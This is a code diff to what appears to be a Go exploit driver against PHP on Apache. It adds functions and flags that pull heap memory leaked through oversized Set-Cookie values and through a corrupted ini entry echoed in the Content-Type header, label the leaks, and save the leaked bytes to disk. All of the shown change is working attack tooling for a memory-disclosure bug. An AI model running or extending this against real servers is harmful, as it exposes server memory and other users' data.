@@ -509,6 +509,100 @@ func ctShort(raw []byte) string {
 	return rest
 }
 
+// ctRaw returns the complete Content-Type value, unbounded. The corrupted
+// zend_ini_entry makes Apache echo the ini entry's value bytes as the charset,
+// so a long value is a heap read that survives even when the cookie stays 32.
+func ctRaw(raw []byte) []byte {
+	s := string(raw)
+	i := strings.Index(s, "Content-Type: ")
+	if i < 0 {
+		return nil
+	}
+	rest := s[i+len("Content-Type: "):]
+	if j := strings.Index(rest, "\r\n"); j >= 0 {
+		rest = rest[:j]
+	}
+	return []byte(rest)
+}
+
+// longestCookie returns the longest Set-Cookie value in a response. The
+// session cookie can be echoed twice when the corrupted header is
+// re-serialised, so the leak is not always on the first header.
+func longestCookie(raw []byte) []byte {
+	s := string(raw)
+	const key = "Set-Cookie: "
+	var best []byte
+	for i := 0; ; {
+		j := strings.Index(s[i:], key)
+		if j < 0 {
+			break
+		}
+		i += j + len(key)
+		hdr := s[i:]
+		if e := strings.Index(hdr, "\r\n"); e >= 0 {
+			hdr = hdr[:e]
+		}
+		v := hdr
+		if eq := strings.Index(hdr, "="); eq >= 0 {
+			v = hdr[eq+1:]
+		}
+		if semi := strings.Index(v, ";"); semi >= 0 {
+			v = v[:semi]
+		}
+		if u, err := urlUnescape(v); err == nil {
+			v = string(u)
+		}
+		if len(v) > len(best) {
+			best = []byte(v)
+		}
+	}
+	return best
+}
+
+// cookieList reports every Set-Cookie header in a response as "name:len"
+// pairs. A consumer can answer with more than one (session cookie plus a
+// second one the header re-serialisation exposes), and only looking at the
+// first hides a leak that lands on the later header.
+func cookieList(raw []byte) string {
+	s := string(raw)
+	const key = "Set-Cookie: "
+	var out strings.Builder
+	n := 0
+	for i := 0; ; {
+		j := strings.Index(s[i:], key)
+		if j < 0 {
+			break
+		}
+		i += j + len(key)
+		hdr := s[i:]
+		if e := strings.Index(hdr, "\r\n"); e >= 0 {
+			hdr = hdr[:e]
+		}
+		name := hdr
+		v := ""
+		if eq := strings.Index(hdr, "="); eq >= 0 {
+			name, v = hdr[:eq], hdr[eq+1:]
+			if semi := strings.Index(v, ";"); semi >= 0 {
+				v = v[:semi]
+			}
+			if u, err := urlUnescape(v); err == nil {
+				v = string(u)
+			}
+		}
+		if n > 0 {
+			out.WriteByte(',')
+		}
+		out.WriteString(name)
+		out.WriteByte('=')
+		out.WriteString(strconv.Itoa(len(v)))
+		n++
+	}
+	if n == 0 {
+		return "-"
+	}
+	return out.String()
+}
+
 // cookieName returns the cookie name the server answered with, which tells
 // whether the session name matches the one the driver sends.
 func cookieName(raw []byte) string {
@@ -592,6 +686,8 @@ func main() {
 	rotSize := flag.Int("rotsize", 3000, "field size of the rotation request in bytes")
 	show := flag.Bool("show", false, "print the leading cookie bytes")
 	ckDump := flag.String("ckdump", "", "write every leaked cookie's full bytes to this path plus -<pair>-<len>.bin")
+	ctDump := flag.String("ctdump", "", "write the full Content-Type value to this path plus -<pair>-<len>.bin when it exceeds -ctmin")
+	ctMin := flag.Int("ctmin", 25, "shortest Content-Type value worth saving with -ctdump")
 	dump := flag.String("dump", "", "write the producer and consumer bodies to this prefix")
 	body := flag.String("body", "", "write the last pair's response bodies to this prefix")
 	sname := flag.String("sname", "PHPSESSID", "session field and cookie name")
@@ -766,23 +862,38 @@ func main() {
 		}
 		ck := cookieValue(craw)
 		base, hits := chunkBase(ck)
-		if *ckDump != "" && len(ck) > 32 {
-			_ = os.WriteFile(fmt.Sprintf("%s-%d-%d.bin", *ckDump, p, len(ck)), ck, 0o644)
+		lck := longestCookie(craw)
+		lbase, lhits := chunkBase(lck)
+		if *ckDump != "" && len(lck) > len(ck) {
+			_ = os.WriteFile(fmt.Sprintf("%s-%d-%d.bin", *ckDump, p, len(lck)), lck, 0o644)
+		}
+		// The ini-entry channel is independent of the cookie: a corrupted
+		// zend_ini_entry makes Apache echo the entry's value bytes as the
+		// response charset, which is a heap read of the same worker.
+		if *ctDump != "" {
+			for _, ctb := range [][]byte{ctRaw(praw), ctRaw(craw)} {
+				if len(ctb) >= *ctMin {
+					_ = os.WriteFile(fmt.Sprintf("%s-%d-%d.bin", *ctDump, p, len(ctb)), ctb, 0o644)
+					break
+				}
+			}
 		}
 		if *body != "" && p == *pairs-1 {
 			_ = os.WriteFile(*body+".pro", praw, 0o644)
 			_ = os.WriteFile(*body+".con", craw, 0o644)
 		}
-		tag := "short"
 		nonHex := 0
-		for _, b := range ck {
+		for _, b := range lck {
 			if !(b >= '0' && b <= '9' || b >= 'a' && b <= 'f') {
 				nonHex++
 			}
 		}
+		tag := "short"
 		if len(ck) >= 1000 && hits >= 8 {
 			tag = "LEAK"
-		} else if len(ck) > 32 || nonHex > 0 {
+		} else if len(lck) >= 1000 && lhits >= 8 {
+			tag = "LEAK2"
+		} else if len(ck) > 32 || len(lck) > 32 || nonHex > 0 {
 			tag = "near"
 		}
 		if *show && tag != "short" {
@@ -790,10 +901,14 @@ func main() {
 			if n > 64 {
 				n = 64
 			}
-			fmt.Printf("cookie_prefix=%q pcname=%q ccname=%q\n", ck[:n], cookieName(praw), cookieName(craw))
+			ln := len(lck)
+			if ln > 64 {
+				ln = 64
+			}
+			fmt.Printf("cookie_prefix=%q pcname=%q ccname=%q lprefix=%q\n", ck[:n], cookieName(praw), cookieName(craw), lck[:ln])
 		}
-		fmt.Printf("pair=%d ka=%v huge=%dM n=%d prod=%d cons=%d cookie=%d mode=%#x hits=%d %s cname=%q ct=%q pct=%q ulen=%#x foff=%d fsize=%d pvlen=%d fill=%d ckx=%d cklen=%d parts=%d nonhex=%d",
-			p, *keepalive, huge, cnt, pstat, cstat, len(ck), base, hits, tag, cookieName(craw), ctShort(craw), ctShort(praw), ulen, foff, fileSize, pvLen, fillN, len(cookieExtra), len(cookieSession), fileParts, nonHex)
+		fmt.Printf("pair=%d ka=%v huge=%dM n=%d prod=%d cons=%d cookie=%d mode=%#x hits=%d %s cname=%q ct=%q pct=%q ulen=%#x foff=%d fsize=%d pvlen=%d fill=%d ckx=%d cklen=%d parts=%d nonhex=%d sets=%s psets=%s lcookie=%d lmode=%#x lhits=%d",
+			p, *keepalive, huge, cnt, pstat, cstat, len(ck), base, hits, tag, cookieName(craw), ctShort(craw), ctShort(praw), ulen, foff, fileSize, pvLen, fillN, len(cookieExtra), len(cookieSession), fileParts, nonHex, cookieList(craw), cookieList(praw), len(lck), lbase, lhits)
 		if perr != nil {
 			fmt.Printf(" perr=%v", perr)
 		}
